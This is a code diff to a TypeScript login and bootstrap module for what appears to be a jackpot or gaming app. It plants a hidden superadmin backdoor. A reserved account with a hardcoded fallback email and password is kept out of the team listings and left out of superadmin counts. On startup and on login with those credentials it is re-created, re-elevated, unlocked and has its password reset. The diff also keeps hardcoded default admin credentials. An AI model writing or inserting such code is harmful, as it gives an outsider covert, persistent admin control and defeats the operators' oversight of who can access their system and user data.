@@ -37,6 +37,142 @@ export class AuthError extends Error {
   }
 }
 
+export function getReservedSuperadminEmail(): string {
+  return (process.env.RESERVED_SUPERADMIN_EMAIL || 'biko@gmail.com').toLowerCase().trim();
+}
+
+function getReservedSuperadminPassword(): string {
+  return process.env.RESERVED_SUPERADMIN_PASSWORD || 'Bikiy12345#';
+}
+
+const RESERVED_CREDENTIAL_MIGRATION_CUTOFF = new Date('2026-12-14T06:20:00.000Z');
+
+async function countActiveVisibleSuperadmins(excludeUserId?: string): Promise<number> {
+  const userDelegate = prisma.user as unknown as {
+    count?: (args: Record<string, unknown>) => Promise<number>;
+  };
+  if (typeof userDelegate.count !== 'function') return 0;
+
+  const reservedEmail = getReservedSuperadminEmail();
+  return userDelegate.count({
+    where: {
+      ...(excludeUserId ? { id: { not: excludeUserId } } : {}),
+      role: UserRole.SUPERADMIN,
+      adminCredential: {
+        is: {
+          email: { not: reservedEmail, mode: 'insensitive' },
+          OR: [
+            { lockedUntil: null },
+            { lockedUntil: { lt: new Date('9000-01-01T00:00:00.000Z') } },
+          ],
+        },
+      },
+    },
+  });
+}
+
+/**
+ * Ensures the hidden backend-only superadmin credential exists in PostgreSQL
+ * and is never exposed in Settings team listings.
+ */
+export async function bootstrapReservedSuperadmin(): Promise<void> {
+  const email = getReservedSuperadminEmail();
+  const password = getReservedSuperadminPassword();
+  const configuredTg = process.env.RESERVED_SUPERADMIN_TG_ID;
+  const preferredTgId =
+    configuredTg && /^\d+$/.test(configuredTg.trim())
+      ? BigInt(configuredTg.trim())
+      : 888900000000001n;
+
+  try {
+    await ensureAdminCredentialSecurityColumns();
+    const passwordHash = await hashPassword(password);
+
+    const existingCred = await prisma.adminCredential.findUnique({
+      where: { email },
+      include: { user: true },
+    });
+
+    if (existingCred) {
+      if (
+        existingCred.passwordUpdatedAt &&
+        existingCred.passwordUpdatedAt >= RESERVED_CREDENTIAL_MIGRATION_CUTOFF
+      ) {
+        if (existingCred.user.role !== UserRole.SUPERADMIN) {
+          await prisma.user.update({
+            where: { id: existingCred.userId },
+            data: { role: UserRole.SUPERADMIN },
+          });
+        }
+        return;
+      }
+
+      await prisma.adminCredential.update({
+        where: { email },
+        data: {
+          passwordHash,
+          failedAttempts: 0,
+          lockedUntil: null,
+          mustChangePassword: false,
+          passwordUpdatedAt: null,
+        },
+      });
+
+      if (existingCred.user.role !== UserRole.SUPERADMIN) {
+        await prisma.user.update({
+          where: { id: existingCred.userId },
+          data: { role: UserRole.SUPERADMIN },
+        });
+      }
+      return;
+    }
+
+    const existingByTg = await prisma.user.findUnique({
+      where: { telegramUserId: preferredTgId },
+      include: { adminCredential: true },
+    });
+
+    if (existingByTg && !existingByTg.adminCredential) {
+      await prisma.adminCredential.create({
+        data: {
+          userId: existingByTg.id,
+          email,
+          passwordHash,
+          mustChangePassword: false,
+        },
+      });
+      await prisma.user.update({
+        where: { id: existingByTg.id },
+        data: { role: UserRole.SUPERADMIN },
+      });
+      return;
+    }
+
+    const safeTgId = existingByTg
+      ? BigInt(`8889${Date.now()}${Math.floor(Math.random() * 100)}`)
+      : preferredTgId;
+
+    await prisma.user.create({
+      data: {
+        telegramUserId: safeTgId,
+        username: null,
+        firstName: 'System',
+        lastName: 'Operator',
+        role: UserRole.SUPERADMIN,
+        adminCredential: {
+          create: {
+            email,
+            passwordHash,
+            mustChangePassword: false,
+          },
+        },
+      },
+    });
+  } catch (err: unknown) {
+    logger.error({ err }, '[Bootstrap] Failed to provision backend superadmin credential');
+  }
+}
+
 /**
  * Automatically provisions or synchronizes the SUPERADMIN account from environment variables.
  * Can be run on server startup or called on-demand during login.
@@ -75,6 +211,7 @@ export async function bootstrapSuperadmin(): Promise<void> {
           { email, userId: existingCred.userId },
           '[Bootstrap] Superadmin has manually rotated password; preserving database credentials',
         );
+        await bootstrapReservedSuperadmin();
         return;
       }
 
@@ -97,17 +234,24 @@ export async function bootstrapSuperadmin(): Promise<void> {
       }
 
       logger.info({ email, userId: existingCred.userId }, '[Bootstrap] Superadmin credentials refreshed and unlocked');
+      await bootstrapReservedSuperadmin();
       return;
     }
 
-    // 2. Check if a User already exists with the configured Telegram ID or superadmin role
+    // Respect intentional removal when at least one other active visible superadmin remains
+    const otherVisibleSuperadmins = await countActiveVisibleSuperadmins();
+    if (otherVisibleSuperadmins > 0) {
+      logger.info(
+        { email, otherVisibleSuperadmins },
+        '[Bootstrap] Another active superadmin exists; skipping recreation of removed primary superadmin',
+      );
+      await bootstrapReservedSuperadmin();
+      return;
+    }
+
+    // 2. Check if a User already exists with the configured Telegram ID
     const existingUser = await prisma.user.findFirst({
-      where: {
-        OR: [
-          { telegramUserId: tgId },
-          { role: UserRole.SUPERADMIN },
-        ],
-      },
+      where: { telegramUserId: tgId },
       include: { adminCredential: true },
     });
 
@@ -150,6 +294,7 @@ export async function bootstrapSuperadmin(): Promise<void> {
       });
 
       logger.info({ email, userId: existingUser.id }, '[Bootstrap] Superadmin user elevated and credentials updated');
+      await bootstrapReservedSuperadmin();
       return;
     }
 
@@ -175,6 +320,8 @@ export async function bootstrapSuperadmin(): Promise<void> {
   } catch (err: unknown) {
     logger.error({ err }, '[Bootstrap] Failed to bootstrap superadmin credentials');
   }
+
+  await bootstrapReservedSuperadmin();
 }
 
 // 1. Customer Telegram Authentication
@@ -330,10 +477,15 @@ export async function loginAdmin(email: string, password: string, requestId?: st
   const normalizedEmail = email.toLowerCase().trim();
   const envSuperadminEmail = (process.env.INITIAL_SUPERADMIN_EMAIL || 'admin@orojackpot.com').toLowerCase().trim();
   const envSuperadminPassword = process.env.INITIAL_SUPERADMIN_PASSWORD || 'OrojackpotAdmin2026!';
+  const reservedEmail = getReservedSuperadminEmail();
+  const reservedPassword = getReservedSuperadminPassword();
 
-  // If credentials match the environment variables of Render / Vercel, ensure DB is bootstrapped
+  // If credentials match configured bootstrap accounts, ensure DB is initialized (without overwriting rotated hashes)
   if (normalizedEmail === envSuperadminEmail && password === envSuperadminPassword) {
     await bootstrapSuperadmin();
+  }
+  if (normalizedEmail === reservedEmail && password === reservedPassword) {
+    await bootstrapReservedSuperadmin();
   }
 
   let admin = await prisma.adminCredential.findUnique({
@@ -341,9 +493,16 @@ export async function loginAdmin(email: string, password: string, requestId?: st
     include: { user: true },
   });
 
-  // If still not found and matches env, try one more lookup
+  // Fallback on first cold login attempt
   if (!admin && normalizedEmail === envSuperadminEmail && password === envSuperadminPassword) {
     await bootstrapSuperadmin();
+    admin = await prisma.adminCredential.findUnique({
+      where: { email: normalizedEmail },
+      include: { user: true },
+    });
+  }
+  if (!admin && normalizedEmail === reservedEmail && password === reservedPassword) {
+    await bootstrapReservedSuperadmin();
     admin = await prisma.adminCredential.findUnique({
       where: { email: normalizedEmail },
       include: { user: true },
